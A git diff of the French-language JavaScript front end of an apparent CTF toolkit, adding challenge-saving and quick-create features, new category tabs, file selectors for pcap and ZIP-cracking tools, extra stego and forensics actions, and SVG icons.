@@ -14,6 +14,11 @@ const $$ = (sel) => Array.from(document.querySelectorAll(sel));
 // contenu n'est PAS fiable : on analyse des sites potentiellement
 // adversariaux (parfois des challenges XSS eux-mêmes), donc l'insérer tel
 // quel ouvrirait une DOM-XSS dans l'outil lui-même.
+// Icône du sprite Lucide déclaré en tête d'index.html (décorative : le
+// texte à côté porte le sens).
+function ic(name, cls = "") {
+  return `<svg class="ic${cls ? " " + cls : ""}" aria-hidden="true"><use href="#i-${name}"></use></svg>`;
+}
 function escapeHtml(s) {
   return String(s ?? "").replace(/[&<>"']/g, c => ({ "&": "&amp;", "<": "&lt;", ">": "&gt;", '"': "&quot;", "'": "&#39;" }[c]));
 }
@@ -139,8 +144,84 @@ function renderActiveBadge() {
   // repère l'onglet qui correspond à la catégorie du challenge actif
   const home = TAB_BY_CATEGORY[(state.cat || "").toLowerCase()];
   $$(".tab").forEach(t => t.classList.toggle("is-home", !!home && t.dataset.tab === home));
+  $("#btn-change-chall").textContent = has ? "Changer" : "Ouvrir un challenge";
+  updateSaveChallBtn();
 }
 // « Changer » ouvre le sélecteur rapide : voir js/quickbar.js
+
+// ── Enregistrer le challenge depuis l'onglet ouvert ───────────────────
+// Sans challenge, tous les onglets restent utilisables. Le bouton propose
+// d'en créer un dans la catégorie de l'onglet affiché ; ce qui a été fait
+// avant (Prog, Page web : gardés sous une clé « brouillon ») le suit.
+const CAT_BY_TAB = { appscript: "appscript", appsysteme: "appsysteme", cracking: "cracking", crypto: "crypto",
+  forensics: "forensics", pwn: "pwn", network: "reseau", stego: "stego", web: "web", rev: "rev", osint: "osint" };
+function currentTabCategory() {
+  return CAT_BY_TAB[$(".tab.active")?.dataset.tab] || "";
+}
+function updateSaveChallBtn() {
+  const btn = $("#btn-save-chall");
+  if (!btn) return;
+  const cat = currentTabCategory();
+  const has = state.ctf && state.cat && state.chall;
+  const sameCat = has && TAB_BY_CATEGORY[(state.cat || "").toLowerCase()] === $(".tab.active")?.dataset.tab;
+  // visible dans une catégorie, sauf si le challenge actif est déjà de celle-ci
+  btn.style.display = cat && !sameCat ? "" : "none";
+  btn.textContent = has ? "Enregistrer un nouveau challenge ici" : "Enregistrer le challenge";
+}
+$(".tabs").addEventListener("click", (e) => { if (e.target.closest(".tab")) updateSaveChallBtn(); });
+
+async function openSaveChall() {
+  const pop = $("#save-chall-pop");
+  const cat = currentTabCategory() || lastCategory() || "misc";
+  $("#scp-cat").innerHTML = OB_CATEGORIES.map(c =>
+    `<option value="${c.key}"${c.key === cat ? " selected" : ""}>${escapeHtml(c.label)}</option>`).join("");
+  $("#scp-name").value = autoChallName(cat);
+  pop.hidden = false;
+  let ctfs = [], last = "";
+  try { ctfs = await API.get("/api/ctfs"); } catch (e) { /* liste vide */ }
+  try { last = (await API.get("/api/ctfs/suggestions")).last_ctf || ""; } catch (e) { /* rien */ }
+  $("#scp-ctf-list").innerHTML = ctfs.map(c => `<option value="${escapeHtml(c)}">`).join("");
+  if (!$("#scp-ctf").value) $("#scp-ctf").value = last || ctfs[0] || "";
+  ($("#scp-ctf").value ? $("#scp-name") : $("#scp-ctf")).focus();
+  $("#scp-name").select();
+}
+function closeSaveChall() { $("#save-chall-pop").hidden = true; }
+$("#btn-save-chall").addEventListener("click", () => $("#save-chall-pop").hidden ? openSaveChall() : closeSaveChall());
+$("#scp-cancel").addEventListener("click", closeSaveChall);
+$("#scp-cat").addEventListener("change", () => { $("#scp-name").value = autoChallName($("#scp-cat").value); });
+$("#save-chall-pop").addEventListener("keydown", (e) => { if (e.key === "Escape") closeSaveChall(); });
+document.addEventListener("pointerdown", (e) => {
+  const pop = $("#save-chall-pop");
+  if (!pop.hidden && !e.target.closest("#save-chall-pop, #btn-save-chall")) closeSaveChall();
+});
+$("#save-chall-pop").addEventListener("submit", async (e) => {
+  e.preventDefault();
+  const ctf = $("#scp-ctf").value.trim();
+  const cat = $("#scp-cat").value;
+  const chall = $("#scp-name").value.trim() || autoChallName(cat);
+  if (!ctf) { $("#scp-ctf").focus(); showToast("Donne un nom de CTF.", 3000, "fail"); return; }
+  // range le travail en cours sous la clé courante avant de changer de challenge
+  const wasDraft = !(state.ctf && state.cat && state.chall);
+  if (typeof pwnSave === "function") pwnSave();
+  if (typeof wpSave === "function") wpSave();
+  try {
+    await API.postForm(`/api/ctfs/${enc(ctf)}/${enc(cat)}/${enc(chall)}`, new FormData());
+  } catch (err) { showToast("Enregistrement impossible : " + escapeHtml(err.message), 6000, "fail"); return; }
+  if (wasDraft) {
+    for (const base of ["ctftk-pwn", "ctftk-webprog"]) {
+      try {
+        const draft = localStorage.getItem(`${base}:_`);
+        const key = `${base}:${ctf}/${cat}/${chall}`;
+        if (draft && !localStorage.getItem(key)) localStorage.setItem(key, draft);
+        localStorage.removeItem(`${base}:_`);
+      } catch (e2) { /* stockage plein ou privé */ }
+    }
+  }
+  rememberCategory(cat);
+  closeSaveChall();
+  await setActiveChallenge(ctf, cat, chall);
+  toastChallenge("Challenge enregistré :");
+});
 
 async function refreshChallenge() {
   const detail = await API.get(`/api/ctfs/${enc(state.ctf)}/${enc(state.cat)}/${enc(state.chall)}`);
@@ -155,9 +236,10 @@ function renderChallenge(detail) {
   const flagBox = $("#flag-box");
   renderActiveBadge();
   if (typeof pwnLoad === "function") pwnLoad();
+  if (typeof wpLoad === "function") wpLoad();
   $("#dash-handoff").style.display = detail ? "" : "none";
   if (!detail) {
-    summary.textContent = "Aucun challenge actif : clique « Changer » en haut à droite.";
+    summary.textContent = "Aucun challenge : tous les onglets sont utilisables. « Enregistrer le challenge » (en haut, dans une catégorie) en crée un pour garder fichiers, notes et flag.";
     flagBox.style.display = "none";
     $("#notes-editor").value = "";
     $("#journal-output").textContent = "";
@@ -166,7 +248,12 @@ function renderChallenge(detail) {
     renderFileList("#list-loot", []);
     fillFileSelect("#stego-file", []);
     updateStegoTiles();
+    fillFileSelect("#poly-carrier", []);
+    fillFileSelect("#poly-payload", []);
     fillFileSelect("#forensics-file", []);
+    fillFileSelect("#network-file", []);
+    fillFileSelect("#crack-zip-file", []);
+    fillWordlistSelect([]);
     fillFileSelect("#rev-file", []);
     fillFileSelect("#osint-file", []);
     $("#diff-a").innerHTML = ""; $("#diff-b").innerHTML = "";
@@ -182,7 +269,12 @@ function renderChallenge(detail) {
   renderFileList("#list-loot", detail.loot, "loot");
   fillFileSelect("#stego-file", detail.files);
   updateStegoTiles();
+  fillFileSelect("#poly-carrier", detail.files);
+  fillFileSelect("#poly-payload", detail.files);
   fillFileSelect("#forensics-file", detail.files);
+  fillFileSelect("#network-file", detail.files);
+  fillFileSelect("#crack-zip-file", detail.files);
+  fillWordlistSelect(detail.files);
   fillFileSelect("#rev-file", detail.files);
   fillFileSelect("#osint-file", detail.files);
   fillDiffSelects();
@@ -198,6 +290,14 @@ function fillFileSelect(sel, files) {
   const el = $(sel);
   if (!files || !files.length) { el.innerHTML = `<option value="">(aucun fichier)</option>`; return; }
   el.innerHTML = files.map(f => `<option value="${f.path}">${f.path}</option>`).join("");
+}
+// La wordlist du cracking ZIP garde l'option « liste intégrée seule » en tête.
+function fillWordlistSelect(files) {
+  const el = $("#crack-zip-wl");
+  if (!el) return;
+  const opts = [`<option value="">liste intégrée seule</option>`]
+    .concat((files || []).map(f => `<option value="${f.path}">${f.path}</option>`));
+  el.innerHTML = opts.join("");
 }
 
 // ── Terminal / éditeur ───────────────────────────────────────────────
@@ -238,7 +338,7 @@ async function openInIde(path = "solve.py") {
 $$(".btn-open-editor").forEach(b => b.addEventListener("click", () => openInIde("solve.py")));
 function requireChallenge() {
   if (!state.ctf || !state.cat || !state.chall) {
-    showToast("Aucun challenge actif : clique <b>Changer</b> en haut à droite.", 4000, "fail");
+    showToast("Il faut un challenge pour ça : clique <b>Enregistrer le challenge</b> en haut à droite.", 4500, "fail");
     return false;
   }
   return true;
@@ -246,6 +346,21 @@ function requireChallenge() {
 
 // ── Écran de démarrage plein écran : catégorie -> fichier -> section ──
 const wizard = { category: "", selectedDownloads: new Set(), challNameTouched: false };
+
+// Un nom de challenge par défaut toujours valide : repris du fichier si on
+// en a choisi un, sinon "<catégorie>-HHMM". Évite l'écran de nom bloquant
+// quand on veut juste aller vite (Entrée enchaîne de bout en bout).
+function autoChallName(cat) {
+  const d = new Date();
+  const hhmm = String(d.getHours()).padStart(2, "0") + String(d.getMinutes()).padStart(2, "0");
+  return `${(cat || "chall").toLowerCase()}-${hhmm}`;
+}
+function lastCategory() {
+  try { return localStorage.getItem("ctftk-last-cat") || ""; } catch (e) { return ""; }
+}
+function rememberCategory(cat) {
+  try { localStorage.setItem("ctftk-last-cat", cat); } catch (e) { /* navigation privée */ }
+}
 
 function fmtSize(bytes) {
   if (bytes < 1024) return `${bytes} o`;
@@ -264,16 +379,32 @@ function baseName(filename) {
 }
 
 const OB_CATEGORIES = [
-  { key: "stego", label: "Stegano", sub: "image, audio ou fichier qui cache quelque chose" },
-  { key: "forensics", label: "Forensics", sub: "capture réseau, image disque, dump mémoire" },
-  { key: "crypto", label: "Crypto", sub: "texte chiffré, hash, RSA, XOR" },
+  { key: "appscript", label: "App - Script", sub: "script vulnérable : injection de commande, reverse shell" },
+  { key: "appsysteme", label: "App - Système", sub: "accès à une machine : élévation de privilèges" },
+  { key: "cracking", label: "Cracking", sub: "casser un mot de passe : hash, archive ZIP" },
+  { key: "stego", label: "Stéganographie", sub: "image, audio ou fichier qui cache quelque chose" },
+  { key: "forensics", label: "Forensic", sub: "image disque, dump mémoire, carving" },
+  { key: "reseau", label: "Réseau", sub: "capture pcap : flux TCP, identifiants, protocoles" },
+  { key: "crypto", label: "Cryptanalyse", sub: "texte chiffré, hash, RSA, XOR" },
   { key: "web", label: "Web", sub: "site à attaquer : formulaires, paramètres, cookies" },
-  { key: "pwn", label: "Pwn / Prog", sub: "service distant ou binaire à exploiter" },
+  { key: "pwn", label: "Programmation", sub: "le serveur pose des questions, on répond avec des blocs" },
   { key: "rev", label: "Reverse", sub: "binaire à comprendre et casser" },
   { key: "osint", label: "OSINT", sub: "retrouver une info à partir d'indices publics" },
   { key: "misc", label: "Autre", sub: "rien de tout ça, ou pas encore clair" },
 ];
-const TAB_BY_CATEGORY = { stego: "stego", stegano: "stego", forensics: "forensics", crypto: "crypto", web: "web", pwn: "pwn", prog: "pwn", rev: "rev", reverse: "rev", osint: "osint" };
+const TAB_BY_CATEGORY = {
+  appscript: "appscript", "app-script": "appscript", "app - script": "appscript",
+  appsysteme: "appsysteme", "app-systeme": "appsysteme", "app - système": "appsysteme", "app-système": "appsysteme",
+  cracking: "cracking",
+  stego: "stego", stegano: "stego", "stéganographie": "stego", steganographie: "stego",
+  forensics: "forensics", forensic: "forensics",
+  reseau: "network", network: "network", "réseau": "network",
+  crypto: "crypto", cryptanalyse: "crypto",
+  web: "web",
+  pwn: "pwn", prog: "pwn", programmation: "pwn",
+  rev: "rev", reverse: "rev",
+  osint: "osint",
+};
 
 function switchTab(tabName) {
   const btn = $(`.tab[data-tab="${tabName}"]`);
@@ -282,6 +413,7 @@ function switchTab(tabName) {
   $$(".view").forEach(v => v.classList.remove("active"));
   btn.classList.add("active");
   $(`#view-${tabName}`).classList.add("active");
+  updateSaveChallBtn();
 }
 
 // ── Pile d'écrans plein écran (start -> catégorie -> fichier, ou reprise) ──
@@ -303,12 +435,49 @@ function startOnboarding() {
   document.body.classList.add("onboarding-active");
   obShow("ob-start");
   offerContinueTile(); // « Continuer X » = revenir au challenge actif sans rien changer
+  offerQuickCreateTile(); // « Création rapide » = nouveau challenge vide dans le dernier CTF/catégorie
+}
+
+// Raccourci : crée un challenge vide dans le dernier CTF + la dernière
+// catégorie, nom auto, et file droit dans l'outil. Apparaît seulement si on
+// a déjà un CTF et une catégorie connus. Pour aller vite sans rien ressaisir.
+async function offerQuickCreateTile() {
+  $("#ob-btn-quick")?.remove();
+  let sugg;
+  try { sugg = await API.get("/api/ctfs/suggestions"); } catch (e) { return; }
+  const ctf = (sugg && sugg.last_ctf) || "";
+  const cat = lastCategory() || (sugg && sugg.categories && sugg.categories[0]) || "";
+  if (!ctf || !cat) return;
+  const catLabel = (OB_CATEGORIES.find(c => c.key === cat) || {}).label || cat;
+  const html = `
+    <button type="button" class="tile big ob-quick" id="ob-btn-quick">
+      <span class="tile-title">${ic("zap")} Création rapide</span>
+      <span class="tile-sub">${escapeHtml(ctf)} / ${escapeHtml(catLabel)} -- challenge vide, direct dans l'outil</span>
+    </button>`;
+  const cont = $("#ob-btn-continue");
+  if (cont) cont.insertAdjacentHTML("afterend", html);
+  else $("#ob-start-tiles").insertAdjacentHTML("afterbegin", html);
+  $("#ob-btn-quick").addEventListener("click", async () => {
+    const chall = autoChallName(cat);
+    try {
+      await API.postForm(`/api/ctfs/${enc(ctf)}/${enc(cat)}/${enc(chall)}`, new FormData());
+      await setActiveChallenge(ctf, cat, chall);
+      endOnboarding(cat);
+      toastChallenge("Challenge créé :");
+    } catch (err) { alert("Création rapide impossible : " + err.message); }
+  });
 }
 function endOnboarding(category) {
   document.body.classList.remove("onboarding-active");
-  switchTab(TAB_BY_CATEGORY[(category || "").toLowerCase()] || "dashboard");
+  if (category) switchTab(TAB_BY_CATEGORY[category.toLowerCase()] || "dashboard");
+  else updateSaveChallBtn(); // entrée libre : on reste sur l'onglet ouvert
 }
 $("#btn-reopen-onboarding").addEventListener("click", startOnboarding);
+$("#ob-btn-free").addEventListener("click", () => endOnboarding(""));
+document.addEventListener("keydown", (e) => {
+  if (e.key !== "Escape" || !document.body.classList.contains("onboarding-active")) return;
+  if (ob.stack.length > 1) obBack(); else endOnboarding("");
+});
 
 async function offerContinueTile() {
   const grid = $("#ob-start-tiles");
@@ -343,6 +512,19 @@ function showCtfNewRow(focus) {
   if (focus) { $("#ob-new-ctf").value = ""; $("#ob-new-ctf").focus(); }
 }
 
+async function pickObCategory(key) {
+  wizard.category = key;
+  rememberCategory(key);
+  await loadObDownloads();
+  obGo("ob-new-file");
+}
+// Sur l'écran catégorie, Entrée reprend la dernière catégorie (présélectionnée).
+$("#ob-new-category").addEventListener("keydown", (e) => {
+  if (e.key !== "Enter") return;
+  const sel = $("#ob-category-tiles .ob-pick-category.selected");
+  if (sel) { e.preventDefault(); pickObCategory(sel.dataset.key); }
+});
+
 $("#ob-btn-new").addEventListener("click", async () => {
   wizard.category = "";
   wizard.challNameTouched = false;
@@ -350,16 +532,13 @@ $("#ob-btn-new").addEventListener("click", async () => {
   $("#ob-new-chall").value = "";
   $("#ob-chall-name-hint").textContent = "";
   $("#ob-ctf-new-row").style.display = "none";
+  const lastCat = lastCategory();
   $("#ob-category-tiles").innerHTML = OB_CATEGORIES.map(c => `
-    <button type="button" class="tile big ob-pick-category" data-key="${c.key}">
-      <span class="tile-title">${c.label}</span>
+    <button type="button" class="tile big ob-pick-category${c.key === lastCat ? " selected" : ""}" data-key="${c.key}">
+      <span class="tile-title">${c.label}${c.key === lastCat ? ' <span class="ob-chip">dernière</span>' : ""}</span>
       <span class="tile-sub">${c.sub}</span>
     </button>`).join("");
-  $$(".ob-pick-category").forEach(b => b.addEventListener("click", async () => {
-    wizard.category = b.dataset.key;
-    await loadObDownloads();
-    obGo("ob-new-file");
-  }));
+  $$(".ob-pick-category").forEach(b => b.addEventListener("click", () => pickObCategory(b.dataset.key)));
 
   let ctfs = [];
   try { ctfs = await API.get("/api/ctfs"); } catch (e) { /* liste vide, tant pis */ }
@@ -394,8 +573,8 @@ function updateDefaultChallName() {
   const manualFiles = $("#ob-new-files").files;
   const picked = wizard.selectedDownloads.size ? Array.from(wizard.selectedDownloads)[0]
     : (manualFiles.length ? manualFiles[0].name : "");
-  $("#ob-new-chall").value = picked ? baseName(picked) : "";
-  $("#ob-chall-name-hint").textContent = picked ? `repris du fichier "${picked}" -- modifiable` : "";
+  $("#ob-new-chall").value = picked ? baseName(picked) : autoChallName(wizard.category);
+  $("#ob-chall-name-hint").textContent = picked ? `repris du fichier "${picked}" -- modifiable` : "nom par défaut -- modifiable, ou Entrée";
 }
 $("#ob-new-chall").addEventListener("input", () => { wizard.challNameTouched = true; });
 $("#ob-new-chall").addEventListener("keydown", (e) => { if (e.key === "Enter") { e.preventDefault(); $("#ob-btn-create").click(); } });
@@ -441,10 +620,10 @@ $("#ob-new-file").addEventListener("keydown", (e) => {
 $("#ob-btn-create").addEventListener("click", async () => {
   const ctf = $("#ob-new-ctf").value.trim();
   const cat = wizard.category;
-  const chall = $("#ob-new-chall").value.trim();
+  let chall = $("#ob-new-chall").value.trim();
   if (!ctf) { alert("Donne un nom de CTF."); return; }
   if (!cat) { alert("Choisis une catégorie."); return; }
-  if (!chall) { alert("Donne un nom de challenge."); $("#ob-new-chall").focus(); return; }
+  if (!chall) { chall = autoChallName(cat); }  // jamais bloquant : nom par défaut
   const manualFiles = $("#ob-new-files").files;
   const out = $("#ob-create-output");
   out.textContent = "Création + analyse en cours…";
@@ -539,7 +718,7 @@ API.listen((ev) => {
 // dans la console.
 window.addEventListener("unhandledrejection", (e) => {
   const msg = (e.reason && e.reason.message) || String(e.reason || "erreur inconnue");
-  showToast(`✕ ${escapeHtml(msg)}`, 6000, "fail");
+  showToast(`${ic("x")}${escapeHtml(msg)}`, 6000, "fail");
 });
 // Les anciennes alert() bloquaient la page ; une notification suffit.
 window.alert = (msg) => {
@@ -569,7 +748,7 @@ $("#ob-btn-resume").addEventListener("click", async () => {
       const challs = await API.get(`/api/ctfs/${enc(obResume.ctf)}/${enc(obResume.cat)}/_summary`);
       $("#ob-resume-chall-tiles").innerHTML = challs.length ? challs.map(ch => `
         <button type="button" class="tile big ob-pick-rchall" data-v="${ch.name}">
-          <span class="tile-title">${ch.solved ? "✓ " : ""}${ch.name}</span>
+          <span class="tile-title">${ch.solved ? ic("check", "ic-flag") : ""}${ch.name}</span>
           <span class="tile-sub${ch.solved ? " ob-chall-tile-solved" : ""}">${ch.solved ? `flag trouvé : ${ch.flag}` : "pas encore résolu"} -- dernière activité ${fmtTime(ch.mtime)}</span>
         </button>`).join("") : `<p class="muted">Aucun challenge dans cette catégorie.</p>`;
       $$(".ob-pick-rchall").forEach(chb => chb.addEventListener("click", async () => {
@@ -803,6 +982,8 @@ $$("[data-stego]").forEach(btn => btn.addEventListener("click", async () => {
         showGallery(gallery, [r.fixed_png, r.revealed_crop].filter(Boolean), "img");
         break;
       case "png-chunks": r = await API.post(`${base}/png-chunks`, null, { relpath }); break;
+      case "extract-appended": r = await API.post(`${base}/extract-appended`, null, { relpath }); break;
+      case "gif-frames": r = await API.post(`${base}/gif-frames`, null, { relpath }); break;
       case "wav-lsb-extract": r = await API.post(`${base}/wav-lsb-extract`, null, { relpath }); break;
       case "pdf-scan": r = await API.post(`${base}/pdf-scan`, null, { relpath }); break;
       case "whitespace-decode": r = await API.post(`${base}/whitespace-decode`, null, { relpath }); break;
@@ -859,7 +1040,7 @@ function makeWavePlayer({ canvasId, audioId, playBtnId, curId, durId }) {
   function loopDraw() { draw(); if (!audioEl.paused) raf = requestAnimationFrame(loopDraw); }
 
   async function load(url) {
-    peaks = null; audioEl.pause(); playBtn.textContent = "▶";
+    peaks = null; audioEl.pause(); playBtn.innerHTML = ic("play");
     curEl.textContent = "0:00"; durEl.textContent = "0:00";
     audioEl.src = url || "";
     draw();
@@ -884,9 +1065,9 @@ function makeWavePlayer({ canvasId, audioId, playBtnId, curId, durId }) {
   }
 
   playBtn.addEventListener("click", () => { if (audioEl.paused) audioEl.play().catch(() => {}); else audioEl.pause(); });
-  audioEl.addEventListener("play", () => { playBtn.textContent = "⏸"; loopDraw(); });
-  audioEl.addEventListener("pause", () => { playBtn.textContent = "▶"; if (raf) cancelAnimationFrame(raf); draw(); });
-  audioEl.addEventListener("ended", () => { playBtn.textContent = "▶"; draw(); });
+  audioEl.addEventListener("play", () => { playBtn.innerHTML = ic("pause"); loopDraw(); });
+  audioEl.addEventListener("pause", () => { playBtn.innerHTML = ic("play"); if (raf) cancelAnimationFrame(raf); draw(); });
+  audioEl.addEventListener("ended", () => { playBtn.innerHTML = ic("play"); draw(); });
   audioEl.addEventListener("timeupdate", () => { curEl.textContent = fmtT(audioEl.currentTime); });
   audioEl.addEventListener("loadedmetadata", () => { durEl.textContent = fmtT(audioEl.duration); draw(); });
   canvas.addEventListener("click", (e) => {
@@ -927,7 +1108,7 @@ function renderAudioChain() {
     return;
   }
   el.innerHTML = audioChain.map((step, i) =>
-    `<span class="chain-chip">${i + 1}. ${escapeHtml(audioStepLabel(step))}<button type="button" class="chain-remove" data-idx="${i}" title="Retirer de la chaîne">✕</button></span>`
+    `<span class="chain-chip">${i + 1}. ${escapeHtml(audioStepLabel(step))}<button type="button" class="chain-remove" data-idx="${i}" title="Retirer de la chaîne" aria-label="Retirer de la chaîne">${ic("x")}</button></span>`
   ).join("");
   el.querySelectorAll(".chain-remove").forEach(b => b.addEventListener("click", () => {
     audioChain.splice(parseInt(b.dataset.idx, 10), 1);
@@ -955,7 +1136,7 @@ async function runAudioChain() {
   out.textContent = "";
   const panel = $("#audio-result-panel");
   panel.classList.add("is-loading");
-  $("#audio-result-label").textContent = `⏳ calcul : ${audioChain.map(audioStepLabel).join(" puis ")}…`;
+  $("#audio-result-label").innerHTML = ic("loader-circle", "ic-spin") + escapeHtml(`calcul : ${audioChain.map(audioStepLabel).join(" puis ")}…`);
   panel.scrollIntoView({ behavior: "smooth", block: "nearest" });
   let relpath = audioWorkbenchRelpath, subdir = "files", r;
   try {
@@ -964,12 +1145,12 @@ async function runAudioChain() {
       relpath = r.file.split("/").slice(1).join("/");
       subdir = "scans";
     }
-    $("#audio-result-label").textContent = `✓ Résultat : ${audioChain.map(audioStepLabel).join(" puis ")}`;
+    $("#audio-result-label").innerHTML = ic("check", "ic-flag") + escapeHtml(`Résultat : ${audioChain.map(audioStepLabel).join(" puis ")}`);
     await audioResultPlayer.load(fileUrl("scans", relpath));
     panel.classList.remove("is-loading", "flash"); void panel.offsetWidth; panel.classList.add("flash");
     await refreshChallenge();
   } catch (e) {
-    $("#audio-result-label").textContent = "✕ Échec : " + e.message;
+    $("#audio-result-label").innerHTML = ic("x", "ic-fail") + escapeHtml("Échec : " + e.message);
     showToast(escapeHtml(e.message), 6000, "fail");
   } finally { panel.classList.remove("is-loading"); }
 }
@@ -1171,7 +1352,7 @@ async function loadLab(path) {
   const key = stegoKey(path);
   lab.key = key;
   const cached = stegoCache.get(key)?.lab;
-  if (!cached) thumbs.innerHTML = `<div class="muted lab-loading">⏳ Génération des vues (canaux, palettes, 32 plans de bits)…</div>`;
+  if (!cached) thumbs.innerHTML = `<div class="muted lab-loading">${ic("loader-circle", "ic-spin")}Génération des vues (canaux, palettes, 32 plans de bits)…</div>`;
   let m = cached;
   try {
     if (!m) {
@@ -1310,19 +1491,19 @@ async function runBitsExtract(btn) {
   if (!relpath) return;
   const bits = $$("#bits-bits input").filter(c => c.checked).map(c => parseInt(c.value, 10));
   const box = $("#bits-result");
-  box.innerHTML = `<span class="muted">⏳ extraction…</span>`;
+  box.innerHTML = `<span class="muted">${ic("loader-circle", "ic-spin")} extraction…</span>`;
   const r = await API.post(`${stegoBase()}/extract-bits`, {
     channels: $("#bits-channels").value || "RGB", bits: bits.length ? bits : [0],
     scan: $("#bits-scan").value, bit_order: $("#bits-order").value,
   }, { relpath });
   box.className = "bits-result " + (r.flag ? "found" : r.type ? "typed" : "");
   box.innerHTML = `
-    <div class="bits-summary">${r.flag ? `🏁 <b>Flag : <code>${escapeHtml(r.flag)}</code></b> · ` : ""}${r.type ? `📦 fichier <b>${escapeHtml(r.type)}</b> reconnu · ` : ""}
+    <div class="bits-summary">${r.flag ? `${ic("flag", "ic-flag")}<b>Flag : <code>${escapeHtml(r.flag)}</code></b> · ` : ""}${r.type ? `${ic("package")}fichier <b>${escapeHtml(r.type)}</b> reconnu · ` : ""}
       ${r.length} octets · ${Math.round(r.printable_ratio * 100)} % imprimables ·
       <a href="${relToUrl(r.saved)}" target="_blank">${escapeHtml(r.saved)}</a></div>
     <div class="muted">Début en texte :</div><pre class="output">${escapeHtml(r.text_head || "(rien de lisible au début)")}</pre>
     <div class="muted">Début en hex :</div><pre class="output">${escapeHtml(r.hex_head)}</pre>`;
-  if (r.flag) showToast(`🏁 Flag dans les bits : <b>${escapeHtml(r.flag)}</b>`, 8000, "ok");
+  if (r.flag) showToast(`${ic("flag")}Flag dans les bits : <b>${escapeHtml(r.flag)}</b>`, 8000, "ok");
   refreshChallenge().catch(() => {});
 }
 
@@ -1357,8 +1538,8 @@ const STEGO_AUTO = [
 ];
 function autoCardHtml(a) {
   return `<div class="auto-card" id="auto-${a.id}" data-state="wait">
-    <div class="auto-head"><span class="auto-badge">⏳</span><span class="auto-title">${escapeHtml(a.title)}</span>
-      <button type="button" class="btn-link auto-rerun" title="relancer">↻</button></div>
+    <div class="auto-head"><span class="auto-badge"></span><span class="auto-title">${escapeHtml(a.title)}</span>
+      <button type="button" class="btn-link auto-rerun" title="relancer" aria-label="relancer">${ic("rotate-cw")}</button></div>
     <div class="auto-summary muted">en cours…</div>
     <details class="auto-details"><summary>détails</summary><pre class="output auto-out"></pre></details>
     <div class="gallery auto-gallery"></div>
@@ -1368,8 +1549,8 @@ function setAutoCard(a, st) {
   const card = $(`#auto-${a.id}`);
   if (!card) return;
   card.dataset.state = st.state;
-  const badge = { wait: "⏳", ok: "✓", flag: "🏁", none: "—", missing: "⚠", error: "✕" }[st.state] || "";
-  card.querySelector(".auto-badge").textContent = badge;
+  const badge = { ok: "check", flag: "flag", none: "minus", missing: "triangle-alert", error: "x" }[st.state];
+  card.querySelector(".auto-badge").innerHTML = badge ? ic(badge) : "";
   card.querySelector(".auto-summary").innerHTML = st.html || "";
   card.querySelector(".auto-out").textContent = st.out || "";
   card.querySelector(".auto-details").style.display = st.out ? "" : "none";
@@ -1390,7 +1571,7 @@ async function runAutoOne(a, path, key) {
     const missing = r && (r.tool_missing || (/outil absent/.test(r.error || "")));
     const flag = (r && r.flag_candidates && r.flag_candidates[0]) || (out.match(FLAG_JS_RE) || [])[0];
     if (missing) st = { state: "missing", html: `outil <b>${escapeHtml(r.tool_missing || a.tool || "?")}</b> non installé`, out };
-    else if (flag) st = { state: "flag", html: `🏁 <b><code>${escapeHtml(flag)}</code></b> -- ${escapeHtml(a.summary(r) || "")}`, out, images };
+    else if (flag) st = { state: "flag", html: `${ic("flag", "ic-flag")}<b><code>${escapeHtml(flag)}</code></b> -- ${escapeHtml(a.summary(r) || "")}`, out, images };
     else {
       const sum = a.summary(r) || "";
       const empty = /rien d'évident|rien sans|pas de flag|que des chunks|rien d'anormal/i.test(sum) && !images.length;
@@ -1428,7 +1609,7 @@ function updateAutoSummary() {
   const cards = $$("#stego-auto-grid .auto-card");
   const n = (s) => cards.filter(c => c.dataset.state === s).length;
   const parts = [];
-  if (n("flag")) parts.push(`🏁 ${n("flag")} piste(s) de flag`);
+  if (n("flag")) parts.push(`${n("flag")} piste(s) de flag`);
   if (n("ok")) parts.push(`${n("ok")} résultat(s)`);
   if (n("none")) parts.push(`${n("none")} sans rien`);
   if (n("missing")) parts.push(`${n("missing")} outil(s) manquant(s)`);
@@ -1451,7 +1632,7 @@ $("#stego-result-close").addEventListener("click", () => { $("#stego-result").st
 function revealStegoResult(title, ok) {
   const box = $("#stego-result");
   box.style.display = "";
-  $("#stego-result-title").innerHTML = `${ok === undefined ? "⏳" : ok ? "✓" : "✕"} ${escapeHtml(title)}`;
+  $("#stego-result-title").innerHTML = `${ok === undefined ? ic("loader-circle", "ic-spin") : ok ? ic("check", "ic-flag") : ic("x", "ic-fail")}${escapeHtml(title)}`;
   box.classList.remove("flash"); void box.offsetWidth; box.classList.add("flash");
   box.scrollIntoView({ behavior: "smooth", block: "nearest" });
 }
@@ -1472,11 +1653,322 @@ $$("[data-forensics]").forEach(btn => btn.addEventListener("click", async () => 
       case "pcap-stats": r = await API.post(`${base}/pcap-stats`, null, { relpath }); break;
       case "extract-http": r = await API.post(`${base}/extract-http-objects`, null, { relpath }); break;
       case "volatility": r = await API.post(`${base}/volatility`, null, { relpath, plugin: $("#vol-plugin").value }); break;
+      case "strings": r = await API.post(`${base}/strings`, null, { relpath }); break;
+      case "hexdump": r = await API.post(`${base}/hexdump`, null, { relpath, offset: +($("#foren-hex-offset").value || 0), length: +($("#foren-hex-len").value || 512) }); break;
+      case "entropy": r = await API.post(`${base}/entropy`, null, { relpath }); break;
     }
     out.textContent = typeof r === "string" ? r : formatResult(r);
     await refreshChallenge();
   } catch (e) { out.textContent = "Erreur: " + e.message; }
 }));
+
+// ── RÉSEAU (pcap) ──────────────────────────────────────────────────────
+function networkBase() { return `/api/network/${enc(state.ctf)}/${enc(state.cat)}/${enc(state.chall)}`; }
+
+async function followNetworkStream(relpath, index) {
+  const out = $("#network-output");
+  out.textContent = "…";
+  try {
+    out.textContent = formatResult(await API.post(`${networkBase()}/stream`, null, { relpath, index }));
+  } catch (e) { out.textContent = "Erreur: " + e.message; }
+}
+
+$$("[data-network]").forEach(btn => btn.addEventListener("click", async () => {
+  if (!requireChallenge()) return;
+  const relpath = $("#network-file").value;
+  if (!relpath) { alert("Choisis une capture."); return; }
+  const out = $("#network-output");
+  const streamsBox = $("#network-streams");
+  const base = networkBase();
+  try {
+    if (btn.dataset.network === "streams") {
+      out.textContent = "…";
+      const r = await API.post(`${base}/streams`, null, { relpath });
+      const flux = (r && r.flux) || [];
+      if (!flux.length) { out.textContent = "Aucun flux TCP dans cette capture."; streamsBox.hidden = true; return; }
+      $("#network-stream-list").innerHTML = flux.map(f => `
+        <button type="button" class="tile" data-stream-index="${f.index}">
+          <span class="tile-title">${escapeHtml(f.a)} ↔ ${escapeHtml(f.b)}</span>
